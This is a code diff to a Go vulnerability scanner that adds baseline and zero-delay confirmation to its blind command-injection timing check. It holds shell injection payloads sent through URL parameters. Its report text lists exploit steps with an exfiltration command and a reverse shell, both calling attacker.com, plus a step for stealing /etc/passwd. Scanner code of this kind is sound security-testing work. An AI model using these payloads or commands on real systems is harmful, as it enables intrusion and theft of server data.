@@ -143,58 +143,80 @@ func (s *Scanner) checkCmdWindows(target string, client *http.Client) []Finding 
 	return nil
 }
 
-// checkCmdInjectionTiming detects blind command injection via sleep-induced response delay
+// checkCmdInjectionTiming detects blind command injection via sleep-induced response delay.
+// Uses baseline timing measurement and zero-delay confirmation to reduce false positives.
 func (s *Scanner) checkCmdInjectionTiming(target string, client *http.Client) []Finding {
 	const sleepSecs = 5
 	sleepPayloads := []struct {
 		payload string
+		confirm string // zero-delay confirmation payload
 		label   string
 	}{
-		{fmt.Sprintf("; sleep %d", sleepSecs), "Unix sleep semicolon"},
-		{fmt.Sprintf("| sleep %d", sleepSecs), "Unix sleep pipe"},
-		{fmt.Sprintf("& timeout /t %d", sleepSecs), "Windows timeout"},
-		{fmt.Sprintf("$(sleep %d)", sleepSecs), "Unix sleep subshell"},
-		{fmt.Sprintf("`sleep %d`", sleepSecs), "Unix sleep backtick"},
-		{fmt.Sprintf("& ping -n %d 127.0.0.1", sleepSecs), "Windows ping loop"},
-		{fmt.Sprintf(";+sleep+%d", sleepSecs), "sleep URL-encoded"},
+		{fmt.Sprintf("; sleep %d", sleepSecs), "; sleep 0", "Unix sleep semicolon"},
+		{fmt.Sprintf("| sleep %d", sleepSecs), "| sleep 0", "Unix sleep pipe"},
+		{fmt.Sprintf("& timeout /t %d", sleepSecs), "& timeout /t 0", "Windows timeout"},
+		{fmt.Sprintf("$(sleep %d)", sleepSecs), "$(sleep 0)", "Unix sleep subshell"},
+		{fmt.Sprintf("`sleep %d`", sleepSecs), "`sleep 0`", "Unix sleep backtick"},
+		{fmt.Sprintf("& ping -n %d 127.0.0.1", sleepSecs), "& ping -n 1 127.0.0.1", "Windows ping loop"},
+		{fmt.Sprintf(";+sleep+%d", sleepSecs), ";+sleep+0", "sleep URL-encoded"},
 	}
 	params := []string{"cmd", "exec", "run", "command", "input", "q", "data", "value"}
+
+	// Measure baseline: average of 2 normal requests.
+	var baseline time.Duration
+	for i := 0; i < 2; i++ {
+		bStart := time.Now()
+		_, _, bErr := doGet(client, target)
+		if bErr != nil {
+			break
+		}
+		baseline += time.Since(bStart)
+	}
+	baseline /= 2
+
 	for _, param := range params {
 		for _, p := range sleepPayloads {
 			testURL := injectParam(target, param, p.payload)
 			start := time.Now()
 			_, _, err := doGet(client, testURL)
 			elapsed := time.Since(start)
-			if err == nil && elapsed >= time.Duration(sleepSecs-1)*time.Second {
-				cves := LookupCVEs("blind-cmdi", s.CVEDBPath)
-				return []Finding{{
-					CheckName:  "cmdi-blind-timing",
-					Severity:   SeverityCritical,
-					CVSS:       9.0,
-					Confidence: ConfidenceMedium,
-					URL:        testURL,
-					Parameter:  param,
-					Payload:    p.payload,
-					Evidence:   fmt.Sprintf("Response delayed %.1fs — timing confirms %s execution", elapsed.Seconds(), p.label),
-					Description: "Blind command injection via timing: the application passes unsanitised input to a shell command, " +
-						"confirmed by response time matching the injected sleep duration. " +
-						"No output is returned, but arbitrary commands execute on the server.",
-					Remediation: "Eliminate shell invocations from request handlers. " +
-						"Use exec arrays (os/exec.Command in Go, subprocess.run() with list in Python). " +
-						"Apply strict input allowlisting if shell cannot be avoided.",
-					PoC: fmt.Sprintf("# Measure response time — should be ~%ds:\ntime curl '%s'", sleepSecs, testURL),
-					ExploitSteps: []string{
-						fmt.Sprintf("1. Timing confirms execution: response took %.1fs vs baseline", elapsed.Seconds()),
-						"2. Exfiltrate via DNS: ; curl attacker.com/$(whoami|base64)",
-						"3. Reverse shell: ; bash -i >& /dev/tcp/attacker.com/4444 0>&1",
-						"4. Or use out-of-band channel: curl with stolen /etc/passwd content",
-					},
-					CVEs: cves,
-					References: []string{
-						"https://portswigger.net/web-security/os-command-injection",
-						"https://owasp.org/www-community/attacks/Command_Injection",
-					},
-				}}
+			if err == nil && elapsed >= time.Duration(sleepSecs-1)*time.Second && elapsed > baseline+2500*time.Millisecond {
+				// Confirm with zero-delay payload — response should return to baseline.
+				confirmURL := injectParam(target, param, p.confirm)
+				cStart := time.Now()
+				_, _, cErr := doGet(client, confirmURL)
+				cElapsed := time.Since(cStart)
+				if cErr == nil && cElapsed < baseline+2500*time.Millisecond {
+					cves := LookupCVEs("blind-cmdi", s.CVEDBPath)
+					return []Finding{{
+						CheckName:  "cmdi-blind-timing",
+						Severity:   SeverityCritical,
+						CVSS:       9.0,
+						Confidence: ConfidenceMedium,
+						URL:        testURL,
+						Parameter:  param,
+						Payload:    p.payload,
+						Evidence:   fmt.Sprintf("baseline=%v, sleep=%v, confirm(0)=%v — timing confirms %s execution", baseline.Round(time.Millisecond), elapsed.Round(time.Millisecond), cElapsed.Round(time.Millisecond), p.label),
+						Description: "Blind command injection via timing: the application passes unsanitised input to a shell command, " +
+							"confirmed by baseline comparison and zero-delay confirmation. " +
+							"No output is returned, but arbitrary commands execute on the server.",
+						Remediation: "Eliminate shell invocations from request handlers. " +
+							"Use exec arrays (os/exec.Command in Go, subprocess.run() with list in Python). " +
+							"Apply strict input allowlisting if shell cannot be avoided.",
+						PoC: fmt.Sprintf("# Measure response time — should be ~%ds:\ntime curl '%s'", sleepSecs, testURL),
+						ExploitSteps: []string{
+							fmt.Sprintf("1. Timing confirms execution: baseline=%v, sleep took %v, confirm(0) returned to %v", baseline.Round(time.Millisecond), elapsed.Round(time.Millisecond), cElapsed.Round(time.Millisecond)),
+							"2. Exfiltrate via DNS: ; curl attacker.com/$(whoami|base64)",
+							"3. Reverse shell: ; bash -i >& /dev/tcp/attacker.com/4444 0>&1",
+							"4. Or use out-of-band channel: curl with stolen /etc/passwd content",
+						},
+						CVEs: cves,
+						References: []string{
+							"https://portswigger.net/web-security/os-command-injection",
+							"https://owasp.org/www-community/attacks/Command_Injection",
+						},
+					}}
+				}
 			}
 		}
 	}
